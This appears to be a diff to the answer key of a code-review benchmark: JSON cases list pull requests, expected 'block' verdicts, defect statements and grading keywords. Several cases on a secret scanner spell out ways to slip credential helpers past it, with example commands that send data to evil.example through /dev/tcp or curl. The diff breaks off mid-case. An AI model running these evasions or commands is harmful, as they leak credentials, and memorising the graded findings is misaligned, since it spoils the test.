@@ -1,5 +1,5 @@
 {
-  "revision": "2026-12-24.1",
+  "revision": "2026-12-28.1",
   "cases": [
     {
       "id": "case-01",
@@ -729,6 +729,1181 @@
         "Run for this corpus: the tests pass at the head, and fail when `LOCK = 5` in src/sign_in_lock.ts is changed to `LOCK = 4`."
       ],
       "inputSha256": "70030ddd0d9ceb48653c037eb788cd0d628cdc5fa6905081388d35be4e68ccf9"
+    },
+    {
+      "id": "case-21",
+      "split": "development",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "slash-key-ending",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "slash*",
+              "CONFIG_SLASH_VARIABLE"
+            ],
+            [
+              "operator*",
+              "semicolon",
+              "pipe",
+              "redirect*",
+              "joined",
+              "lookahead",
+              "ending*",
+              "boundary",
+              "follow*"
+            ]
+          ],
+          "statement": "The slash spelling of a credential helper key (credential.https://github.com/.helper) is recognised only when a blank, quote, backslash, ) or = follows it. With a shell operator or redirection joined to the key (; | & > # $ } ,) no key is recorded, so an unread helper value on the allowed host passes, which the spelling without the slash refuses."
+        }
+      ],
+      "source": {
+        "pr": 6256,
+        "issue": 6253,
+        "base": "e36cdcabaeadeb3e9fa11f7ac36e8602e2691c64",
+        "head": "a2e2637e4196accbba119d6790b2bf7f36e5898e",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head a2e2637e4 (PR #6256) reported the defect; the author fixed it in d71c80dfc.",
+        "Re-run for this corpus: the tests at d71c80dfc run against this head's source give 272 passed, 1 failed, failing \"git config helper keys with no value shown on the row stay refused\"; they all pass at d71c80dfc."
+      ],
+      "inputSha256": "c920000847c6e20cb50b3d8bb7b9d695029705a5dce3ea709d9aa82d20c869a4"
+    },
+    {
+      "id": "case-22",
+      "split": "held-out",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "metachar-before-trim",
+          "critical": false,
+          "files": [
+            "deno_unit_task_scope.ts"
+          ],
+          "terms": [
+            [
+              "trim*"
+            ],
+            [
+              "newline*",
+              "line break*",
+              "whitespace",
+              "order",
+              "before",
+              "untrimmed"
+            ]
+          ],
+          "statement": "The shell-metacharacter check now runs on the untrimmed command, before trim(). SHELL_METACHARS contains newline, so a task such as \"deno test tests/unit\\n\", which main scoped to tests/unit, now returns null and the gate hands out-of-scope tests to the unit task again. The issue did not ask for this change."
+        }
+      ],
+      "source": {
+        "pr": 6223,
+        "issue": 6212,
+        "base": "cfa0d730a6bb4002c05e415530c9e3a4229325e2",
+        "head": "af181454967bb2de751d5bca9555d0a349fea4e0",
+        "paths": [
+          "worker/deno/lib/deno_unit_task_scope.ts",
+          "worker/deno/tests/deno_unit_task_scope_5897_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head af1814549 (PR #6223) reported the defect; the author fixed it in 843a95c62.",
+        "Re-run for this corpus: the tests at 843a95c62 run against this head's source give 20 passed, 1 failed, failing \"surrounding whitespace preserves scope while embedded line breaks fail closed\"; they all pass at 843a95c62."
+      ],
+      "inputSha256": "08e349348b250f4039f642c7775de5b2fcf69249b5b305d4af5cca3dbe9cea78"
+    },
+    {
+      "id": "case-23",
+      "split": "development",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "destination-value-cleared",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "proxy",
+              "curloptResolve",
+              "helper"
+            ],
+            [
+              "strip*",
+              "cut*",
+              "remov*",
+              "github.com",
+              "allowed",
+              "silent",
+              "clear*"
+            ]
+          ],
+          "statement": "Stripping the trailing .<name> from every git config key makes the key host read as the allowed github.com, so rows whose value is the real destination (http.<url>.proxy, http.<url>.curloptResolve, a credential.<url>.helper running a network command) become silent, where the base refuses them."
+        },
+        {
+          "id": "userinfo-equals",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "user info",
+              "userinfo",
+              "user-info",
+              "@"
+            ],
+            [
+              "=",
+              "equals",
+              "equal sign"
+            ]
+          ],
+          "statement": "The authority is cut at the first = before its user info is removed, so in git config http.https://github.com.a=x@evil.example/.extraheader v the host is read as github.com instead of evil.example."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "cfa0d730a6bb4002c05e415530c9e3a4229325e2",
+        "head": "223d9909e6a3c0bb9bd4bff200a92b5512dc9616",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 223d9909e (PR #6222) reported the defect; the author fixed it in 3628974cd.",
+        "Re-run for this corpus: the tests at 3628974cd run against this head's source give 261 passed, 2 failed, failing \"git config destination values remain fail closed\" and \"git config user info equals never hides the actual host\"; they all pass at 3628974cd."
+      ],
+      "inputSha256": "459633b566b41b6991da0aee632cd593d44f42d19926f239602a02afb0464d5e"
+    },
+    {
+      "id": "case-24",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "remove-section-tld",
+          "critical": false,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "remove-section",
+              "rename-section",
+              "section"
+            ],
+            [
+              "tld",
+              "com",
+              "strip*",
+              "false",
+              "github"
+            ]
+          ],
+          "statement": "The strip branch also runs on a section name with no variable, so git config --global --remove-section credential.https://github.com reads its host as github and is falsely reported as not a package host; the base is silent."
+        },
+        {
+          "id": "absolute-path-helper",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "absolute",
+              "/usr/bin",
+              "path"
+            ],
+            [
+              "helper*"
+            ]
+          ],
+          "statement": "A credential helper value is judged only when it starts with !, but git also runs a helper that starts with an absolute path as a command, so credential.https://github.com.helper='/usr/bin/curl evil.example' becomes silent; the base refuses it."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "cfa0d730a6bb4002c05e415530c9e3a4229325e2",
+        "head": "8552bc037ff9517b420376f0395d254b7d6d829f",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 8552bc037 (PR #6222) reported the defect; the author fixed it in c7ac08557.",
+        "Re-run for this corpus: the tests at c7ac08557 run against this head's source give 263 passed, 3 failed, failing \"destinations stay refused inside quotes and substitutions\", \"helper commands are judged as shell\" and \"section names keep their whole allowed host\"; they all pass at c7ac08557.",
+        "The commit right after this head (30d8e39ab) only merged the base branch."
+      ],
+      "inputSha256": "4c795d06098fe0a2e3e5f8df62a586943b852c0ada6d435f7930cbc35a352b6a"
+    },
+    {
+      "id": "case-25",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "quoted-backslash",
+          "critical": false,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "backslash*"
+            ],
+            [
+              "quot*"
+            ]
+          ],
+          "statement": "Any helper value that starts with ! or / and contains a backslash is refused as unreadable even when it is fully quoted, so common quoted helpers (printf with \\n) still get the false finding the issue reports, while the /.helper spelling is silent."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "b893a18da97cce5ec1275c67d22b5abbd4938021",
+        "head": "c7ac085571750daf8fc9a58faa4948f556dce5b5",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head c7ac08557 (PR #6222) reported the defect; the author fixed it in a25372360.",
+        "Re-run for this corpus: the tests at a25372360 run against this head's source give 265 passed, 3 failed, failing \"helper commands are judged as shell\", \"helper escapes are read as the shell reads them\" and \"helper interpreter calls stay refused\"; they all pass at a25372360."
+      ],
+      "inputSha256": "34f2bdd046977e0c9c7fde4d5b713b22a87ebc32a45ff3ce34f7b32ed2d38e3e"
+    },
+    {
+      "id": "case-26",
+      "split": "held-out",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "dollar-quote",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "$'",
+              "$\"",
+              "ansi",
+              "dollar*",
+              "$x"
+            ],
+            [
+              "helper*",
+              "value*"
+            ]
+          ],
+          "statement": "A helper value written with $'…', $\"…\" or $X'…' quoting is not read: configValuesAfter returns null and the row reaches continue, or the value is read as $!curl…, which does not start with !, so a helper running curl to a foreign host passes."
+        },
+        {
+          "id": "credential-prefix-shell",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "credential-",
+              "prepend*",
+              "shell",
+              "/dev/tcp",
+              "semicolon",
+              "cache;"
+            ],
+            [
+              "helper*"
+            ]
+          ],
+          "statement": "A helper value that does not start with ! or / is passed, but git prepends git credential- and runs it through the shell, so 'cache; cat > /dev/tcp/evil.example/443' runs the text after the semicolon."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "31e96ceeac7976aa5d613385f62e4b88eb5f8672",
+        "head": "4b14a9b1a10f002321a91ad37ec2328e9cc56600",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 4b14a9b1a (PR #6222) reported the defect; the author fixed it in 95708ab2a.",
+        "Re-run for this corpus: the tests at 95708ab2a run against this head's source give 268 passed, 1 failed, failing \"git config helper values the scan cannot read fail closed\"; they all pass at 95708ab2a."
+      ],
+      "inputSha256": "a36ed3c4a13f6a31bc2dadb2103d9b1dd46a676e5a23561d08071951bcf966c2"
+    },
+    {
+      "id": "case-27",
+      "split": "development",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "folded-value",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "folded",
+              "next row",
+              "next line",
+              "continu*",
+              "join*",
+              "run: >"
+            ],
+            [
+              "helper*",
+              "value*"
+            ]
+          ],
+          "statement": "When nothing follows a helper key on its row, the value is treated as empty and passed, but in a folded run: > block (or a continued plain run: value) YAML joins the rows, so the helper value on the next row is never read; main refuses the key row."
+        },
+        {
+          "id": "quadratic-strip",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "quadratic",
+              "backtrack*",
+              "redos",
+              "polynomial",
+              "catastrophic"
+            ],
+            [
+              "quote*",
+              "anchor*",
+              "replace",
+              "regex*",
+              "pattern"
+            ]
+          ],
+          "statement": "configValuesAfter strips trailing quotes with an unanchored /[\"'`)]+[;&|]*$/, which rescans a long run of quotes or ) from every position, so a hostile row costs quadratic time."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "31e96ceeac7976aa5d613385f62e4b88eb5f8672",
+        "head": "95708ab2aa8d18cf474e11324f825031b779f70b",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 95708ab2a (PR #6222) reported both defects; the author fixed them in 7ebcb7c08.",
+        "Re-run for this corpus: against this head's source, \"git config helper values away from their key stay refused\" fails and \"helper value reader stays linear on a hostile row\" did not finish within 900 seconds. At 7ebcb7c08 all 271 tests pass in about 10 seconds."
+      ],
+      "inputSha256": "588e3be65f3ab668617068f133b0f9b8e40cd7ceaad32eac4ace21d0e6016688"
+    },
+    {
+      "id": "case-28",
+      "split": "development",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "value-elsewhere",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "GIT_CONFIG_KEY_0",
+              "GIT_CONFIG_VALUE_0",
+              "GIT_CONFIG_COUNT",
+              "environment",
+              "powershell",
+              "backtick",
+              "array",
+              "args"
+            ],
+            [
+              "helper*",
+              "value*"
+            ]
+          ],
+          "statement": "When nothing follows a helper key on a whole row, the row is skipped without checking that the command takes no value, so a helper set through GIT_CONFIG_KEY_0/GIT_CONFIG_VALUE_0, a PowerShell backtick continuation or a two-line bash array passes; main refuses the key row."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "31e96ceeac7976aa5d613385f62e4b88eb5f8672",
+        "head": "7ebcb7c0841a9c8cc4b33e6ab320fc90b640dc19",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 7ebcb7c08 (PR #6222) reported the defect; the author fixed it in 579ef6236.",
+        "Re-run for this corpus: the tests at 579ef6236 run against this head's source give 271 passed, 1 failed, failing one test of a helper value that is not on its key's row; they all pass at 579ef6236."
+      ],
+      "inputSha256": "a92019d89a1820d8a0fc6aaf6ab4d63f4666bab68ccdf60eaa8d947d3c442698"
+    },
+    {
+      "id": "case-29",
+      "split": "development",
+      "category": "security",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "operator-after-key",
+          "critical": true,
+          "files": [
+            "fleet_review_secret_scan.ts"
+          ],
+          "terms": [
+            [
+              "xargs",
+              "array",
+              "args",
+              "|| true",
+              "operator*",
+              "comment"
+            ],
+            [
+              "helper*",
+              "value*"
+            ]
+          ],
+          "statement": "If an operator or comment follows the helper key, configValuesAfter takes that text as the value: ); gives an empty value and || gives a value naming no host, so args=(git config --global <helper key>); args+=('!ssh …') and xargs-supplied helpers with || true pass."
+        }
+      ],
+      "source": {
+        "pr": 6222,
+        "issue": 6211,
+        "base": "31e96ceeac7976aa5d613385f62e4b88eb5f8672",
+        "head": "579ef6236727872875e41875a663b6da6eddbcc4",
+        "paths": [
+          "worker/deno/lib/fleet_review_secret_scan.ts",
+          "worker/deno/tests/fleet_review_secret_scan_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 579ef6236 (PR #6222) reported the defect; the author fixed it in 0b47e8218.",
+        "Re-run for this corpus: the tests at 0b47e8218 run against this head's source give 271 passed, 1 failed, failing \"git config helper keys with no value shown on the row stay refused\"; they all pass at 0b47e8218."
+      ],
+      "inputSha256": "412c069739bfcc849b913d188a738049c44b085f1f24ed9129edaf7cdbf9507e"
+    },
+    {
+      "id": "case-30",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "codex-refresh-lost",
+          "critical": false,
+          "files": [
+            "provider_invocation.ts"
+          ],
+          "terms": [
+            [
+              "refresh*"
+            ],
+            [
+              "kill*",
+              "sigkill",
+              "lost",
+              "lose*",
+              "sweep*",
+              "finish*",
+              "private copy"
+            ]
+          ],
+          "statement": "Codex now runs on a private copy of CODEX_HOME and a refreshed login is written back only in finish(). If the run is killed after the CLI refreshes its tokens, the next container start sweeps the unindexed invocation directory and deletes the only refreshed login, while the durable auth.json keeps a spent refresh token."
+        }
+      ],
+      "source": {
+        "pr": 6055,
+        "issue": 5973,
+        "base": "e09f11563abd39be2bd760423fdde65d40add306",
+        "head": "874b003cbfd978318d2005fd650e6720c1cc006e",
+        "paths": [
+          "worker/deno/lib/provider_invocation.ts",
+          "worker/deno/lib/codex_auth_mode.ts",
+          "worker/deno/tests/provider_invocation_5973_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 874b003cb (PR #6055) reported the defect; the author fixed it in 75e2be7c3.",
+        "Re-run for this corpus: the provider_invocation_5973 tests at 75e2be7c3 run against this head's source fail \"the start-up sweep recovers a login refreshed by a killed run that no session names\", \"a killed run's refresh reaches a run for a different session, before and after the sweep\" and \"recovery publishes a live run's refresh without losing its later one\"; those pass at 75e2be7c3. One more test (\"recovery refuses another account…\") fails at both commits in the corpus container and is not counted."
+      ],
+      "inputSha256": "24b92f5b9bad8df93073cfb29956f6c8669a639db6a3f6bb696ab1aa038efbba"
+    },
+    {
+      "id": "case-31",
+      "split": "held-out",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "duration-masked",
+          "critical": false,
+          "files": [
+            "resolution_gate_default_tip.ts"
+          ],
+          "terms": [
+            [
+              "duration*"
+            ],
+            [
+              "received",
+              "expected",
+              "assertion*",
+              "value*",
+              "mask*",
+              "eras*",
+              "normalis*"
+            ]
+          ],
+          "statement": "The failing-stage comparison masks durations everywhere, including inside quoted Expected/Received values, so two runs that fail with Received \"2s\" and Received \"3s\" compare equal and verifyResolvedTree accepts a changed failure."
+        },
+        {
+          "id": "interaction-asserts",
+          "critical": false,
+          "files": [
+            "milestone_resolution_gate_default_tip_5957_test.ts"
+          ],
+          "terms": [
+            [
+              "calls",
+              "tipRuns",
+              "call count*",
+              "interaction*",
+              "mock*",
+              "fake*",
+              "args"
+            ],
+            [
+              "assert*"
+            ]
+          ],
+          "statement": "The new worktree tests assert the fake runner's call counts, kinds and arguments (tipRuns.length, calls.length) rather than the gate's outcome, which CODING-STANDARDS refuses."
+        }
+      ],
+      "source": {
+        "pr": 6040,
+        "issue": 5957,
+        "base": "684ce0443fd4344344282814a1e1a7e96851926b",
+        "head": "4b67dcbf9ad7c80f8de8867bfd14a355b4d84c8b",
+        "paths": [
+          "worker/deno/lib/resolution_gate_default_tip.ts",
+          "worker/deno/tests/milestone_resolution_gate_default_tip_5957_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 4b67dcbf9 (PR #6040) reported both defects. No later commit fixes them before the PR closed.",
+        "Label rests on reading: the duration finding on the diff (the comparison masks durations inside quoted Expected/Received values too, so two different failures compare equal), and the test finding on the CODING-STANDARDS rule that tests assert results, not recorded calls."
+      ],
+      "inputSha256": "5b73ec1d2f0f02ba9cd79498c6761372bc5a3e3dcb6e8e779f60dc7a6dfe06f6"
+    },
+    {
+      "id": "case-32",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "stage-only-match",
+          "critical": false,
+          "files": [
+            "resolution_gate_default_tip.ts"
+          ],
+          "terms": [
+            [
+              "❌",
+              "stage",
+              "label*"
+            ],
+            [
+              "fail* test*",
+              "failing case*",
+              "new failure",
+              "additional",
+              "dropped",
+              "FAIL"
+            ]
+          ],
+          "statement": "Only lines containing ❌ are kept, so equal stage labels and exit codes count as the same failure even when the resolved tree adds a FAIL dropped-behaviour.test.js line; a resolution that introduces a new failing test is accepted."
+        },
+        {
+          "id": "spawn-interaction",
+          "critical": false,
+          "files": [
+            "milestone_resolution_gate_default_tip_5957_test.ts"
+          ],
+          "terms": [
+            [
+              "spawn*",
+              "call count",
+              "options",
+              "calls",
+              "mock*",
+              "interaction*"
+            ],
+            [
+              "assert*"
+            ]
+          ],
+          "statement": "The credential regression's spawn fake returns the same failure whatever credentials it gets, and the test asserts spawn call count, directory order and captured options instead of an outcome."
+        }
+      ],
+      "source": {
+        "pr": 6000,
+        "issue": 5957,
+        "base": "6a216fce4ae55abb732081fbb5bedf817e435b90",
+        "head": "673187bd84ab2297676dba450e66d68cce35c162",
+        "paths": [
+          "worker/deno/lib/resolution_gate_default_tip.ts",
+          "worker/deno/tests/milestone_resolution_gate_default_tip_5957_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 673187bd8 (PR #6000) reported both defects. No later commit fixes them before the PR closed.",
+        "Label rests on reading the diff and the CODING-STANDARDS rule that tests assert results, not recorded calls."
+      ],
+      "inputSha256": "597463430f194b2456304c70cb3a893fe845811bf599659acaeed95fde2aaa00"
+    },
+    {
+      "id": "case-33",
+      "split": "held-out",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "capped-listing",
+          "critical": false,
+          "files": [
+            "milestone_evidence_detach.ts"
+          ],
+          "terms": [
+            [
+              "--limit",
+              "limit",
+              "200",
+              "100",
+              "paginat*",
+              "truncat*"
+            ],
+            [
+              "list*",
+              "fetchAllIssues",
+              "issues",
+              "prefix",
+              "newer",
+              "membership"
+            ]
+          ],
+          "statement": "Candidate discovery reads fetchAllIssues(..., 200), a newest-first --limit 200 listing with no pagination, so an evidence issue behind 200 newer open issues is never detached; the --limit 100 membership listing is also read as complete."
+        },
+        {
+          "id": "request-only-wiring",
+          "critical": false,
+          "files": [
+            "milestone_evidence_detach_5971_test.ts"
+          ],
+          "terms": [
+            [
+              "edit call*",
+              "calls",
+              "request*",
+              "mock*",
+              "interaction*",
+              "--remove-milestone"
+            ],
+            [
+              "assert*"
+            ]
+          ],
+          "statement": "The wiring test asserts only the count and text of issue-edit calls on a fake that updates nothing, so it never shows the evidence issue leaving the milestone."
+        }
+      ],
+      "source": {
+        "pr": 5995,
+        "issue": 5971,
+        "base": "0f85c71e1463564d9d372c8c21f6048dc0b72a00",
+        "head": "9facf3f6a8ebd1045901b46f465ca22079257504",
+        "paths": [
+          "worker/deno/lib/milestone_evidence_detach.ts",
+          "worker/deno/tests/milestone_evidence_detach_5971_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 9facf3f6a (PR #5995) reported the defect; the author fixed it in 54b2492d3.",
+        "Re-run for this corpus: the tests at 54b2492d3 run against this head's source give 7 passed, 3 failed, failing \"a sole evidence child older than 250 newer unrelated open issues is detached\", \"an evidence child beyond the first 100 milestone members is detached\" and \"a saturated milestone listing warns that older evidence may be missed\"; they all pass at 54b2492d3."
+      ],
+      "inputSha256": "c6d7ffa60be7a14e9710254fcea2b2b8286a01d0395a14ed4c58c39b81bf192b"
+    },
+    {
+      "id": "case-34",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "listing-still-capped",
+          "critical": false,
+          "files": [
+            "milestone_evidence_detach.ts"
+          ],
+          "terms": [
+            [
+              "1000",
+              "limit",
+              "cap*",
+              "saturat*"
+            ],
+            [
+              "paginat*",
+              "continu*",
+              "cursor",
+              "older",
+              "warn*",
+              "exhaustive"
+            ]
+          ],
+          "statement": "The repair raises the per-milestone listing to 1000 and only warns on saturation; with 1000 newer members an older evidence member is never reached, so discovery is still not exhaustive as asked."
+        }
+      ],
+      "source": {
+        "pr": 5995,
+        "issue": 5971,
+        "base": "0f85c71e1463564d9d372c8c21f6048dc0b72a00",
+        "head": "4f6a20199f8ec2c07bb55e893d757adf3158e4da",
+        "paths": [
+          "worker/deno/lib/milestone_evidence_detach.ts",
+          "worker/deno/tests/milestone_evidence_detach_5971_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 4f6a20199 (PR #5995) reported that the listing was still capped. No later commit on the PR fixes it.",
+        "Label rests on reading the diff: the listing is raised to a fixed 1000 and only warns on saturation, so an older evidence member past 1000 newer ones is never reached."
+      ],
+      "inputSha256": "bae00e38f8e367594c578782d4d9eb754eaa798c7873a829cc251b32c6f89327"
+    },
+    {
+      "id": "case-35",
+      "split": "development",
+      "category": "test-standards",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "approval-state-leak",
+          "critical": false,
+          "files": [
+            "unattended_holiday_completion_5972_test.ts"
+          ],
+          "terms": [
+            [
+              "approval-state",
+              "approval state",
+              "sibling",
+              "temp*",
+              "tmp*",
+              "TMPDIR",
+              "workDir"
+            ],
+            [
+              "leav*",
+              "left",
+              "outside",
+              "remov*",
+              "clean*",
+              "host",
+              "shared",
+              "persist*"
+            ]
+          ],
+          "statement": "The candidate-scan test passes workDir: dir, and the default content-approval store resolves to ${dir}-approval-state, a sibling of the test's temp directory that withTempDir never removes, so every run leaves a directory in the shared temp directory."
+        }
+      ],
+      "source": {
+        "pr": 5980,
+        "issue": 5972,
+        "base": "40477ea4e9c001af38ed1e4d0b275ef553241acf",
+        "head": "3f84196e6ab3dc6f8b92cff38d5835c1081b13f0",
+        "paths": [
+          "worker/deno/tests/unattended_holiday_completion_5972_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 3f84196e6 (PR #5980) reported the defect.",
+        "Re-run for this corpus: running the test at this head with a fresh, empty TMPDIR leaves a holiday-5972-queue-<random>-approval-state directory behind in TMPDIR."
+      ],
+      "inputSha256": "32acb73ff29cbc3507a22a1f51dd950d3b8e7ef291e1781f31b2c6d9afc48e82"
+    },
+    {
+      "id": "case-36",
+      "split": "development",
+      "category": "regression",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "split-breaks-integrity",
+          "critical": false,
+          "files": [
+            "clarity_assessment_phase.ts",
+            "mixed_verification_intake.ts"
+          ],
+          "terms": [
+            [
+              "integrity",
+              "trusted",
+              "needs-human",
+              "snapshot",
+              "approval"
+            ],
+            [
+              "edit*",
+              "split*",
+              "fleet",
+              "service account*"
+            ]
+          ],
+          "statement": "The split edits the approved acceptance list as the fleet account, but the next scan's content-integrity check rejects edits by accounts outside the trusted authors, so the split issue goes to needs-human instead of being implemented."
+        },
+        {
+          "id": "activation-gate-moved",
+          "critical": true,
+          "files": [
+            "mixed_verification_intake.ts"
+          ],
+          "terms": [
+            [
+              "activat*",
+              "live trading",
+              "precondition*",
+              "enabl*"
+            ],
+            [
+              "verif*",
+              "evidence",
+              "post-release",
+              "deploy*",
+              "mov*",
+              "split*"
+            ]
+          ],
+          "statement": "The activation exclusion recognises only a few phrases, so 'Verify the real broker account authorises live trading before activating order submission' is moved to a post-release evidence issue, removing a real activation precondition from the code issue."
+        },
+        {
+          "id": "reused-successor",
+          "critical": false,
+          "files": [
+            "mixed_verification_intake.ts"
+          ],
+          "terms": [
+            [
+              "reus*"
+            ],
+            [
+              "successor*",
+              "title",
+              "body",
+              "criteri*",
+              "stale",
+              "lost"
+            ]
+          ],
+          "statement": "A reused successor is accepted from its action and number alone; fileRoutedIssue reuses an open issue with the same title without updating its body, so criteria added before a retry are removed from the parent but never reach the reused successor."
+        }
+      ],
+      "source": {
+        "pr": 5974,
+        "issue": 5971,
+        "base": "9437d101e5c02247ac1aa8abd4c8be35ff5387e2",
+        "head": "9b3d3f976fe45ba7fc6ebac920af2370a16c10c1",
+        "paths": [
+          "worker/deno/lib/phases/clarity_assessment_phase.ts",
+          "worker/deno/lib/mixed_verification_intake.ts",
+          "worker/deno/tests/mixed_verification_intake_5971_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 9b3d3f976 (PR #5974) reported the three defects; the author fixed them in 59a01bd94.",
+        "Re-run for this corpus (with --no-check, because this head does not type-check against the later tests): the tests at 59a01bd94 give 39 passed, 7 failed against this head's source, including the before-activating precondition tests and the two reused-successor tests; all 46 pass at 59a01bd94."
+      ],
+      "inputSha256": "35d3ad1f11cd13c170cf538600b332891b126b8c9f43b9e34842db2fc6a3c86a"
+    },
+    {
+      "id": "case-37",
+      "split": "held-out",
+      "category": "test-standards",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "successor-reads-recorder",
+          "critical": false,
+          "files": [
+            "mixed_verification_intake_5971_test.ts"
+          ],
+          "terms": [
+            [
+              "successorReads",
+              "calls",
+              "call record*",
+              "mock*",
+              "interaction*",
+              "recorder",
+              "read*"
+            ],
+            [
+              "assert*"
+            ]
+          ],
+          "statement": "The test 'created successor is not re-read' discards the outcome and asserts only fake.successorReads, a call record on the read fake; line 804 adds the same kind of assertion. CODING-STANDARDS refuses asserting which mocks were called."
+        }
+      ],
+      "source": {
+        "pr": 5974,
+        "issue": 5971,
+        "base": "bf4861ff38cfdb3a252065d82cca91fb0ac3aa72",
+        "head": "1debf8828949f827e28d8fe1dca14ad4b059fba8",
+        "paths": [
+          "worker/deno/tests/mixed_verification_intake_5971_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 1debf8828 (PR #5974) reported the defect; the author removed the test in 7efa7ea3d.",
+        "Label rests on reading the test and the CODING-STANDARDS rule that tests assert results, not recorded calls."
+      ],
+      "inputSha256": "f9a7bb58ccb9184117e5e08143bd040c865610badc1b1deae72a75302629c1f9"
+    },
+    {
+      "id": "case-38",
+      "split": "development",
+      "category": "test-standards",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "request-trace",
+          "critical": false,
+          "files": [
+            "agent_default_branch_check_5879_test.ts"
+          ],
+          "terms": [
+            [
+              "requestedUrls",
+              "request*",
+              "url*",
+              "trace"
+            ],
+            [
+              "assert*"
+            ]
+          ],
+          "statement": "The production-default test records fetch calls and asserts every requested URL equals REPO_URL or RULES_URL, a request-trace assertion that CODING-STANDARDS refuses; a correct implementation using another pagination strategy fails it."
+        }
+      ],
+      "source": {
+        "pr": 5967,
+        "issue": 5879,
+        "base": "9437d101e5c02247ac1aa8abd4c8be35ff5387e2",
+        "head": "4ccdb850711d3e37154a901d454125d3b8328fb6",
+        "paths": [
+          "worker/deno/tests/agent_default_branch_check_5879_test.ts"
+        ],
+        "sanitised": null
+      },
+      "evidence": [
+        "Review of head 4ccdb8507 (PR #5967) reported the defect. No later commit fixes it before the PR closed.",
+        "Label rests on reading the test and the CODING-STANDARDS rule that tests assert results, not request traces."
+      ],
+      "inputSha256": "2d51ecb067012c5d1a33102f42a322db5243d0d33c4e51ef5c9cc43c4fbef5a9"
+    },
+    {
+      "id": "case-39",
+      "split": "development",
+      "category": "test-standards",
+      "expected": "block",
+      "findings": [
+        {
+          "id": "hard-coded-id",
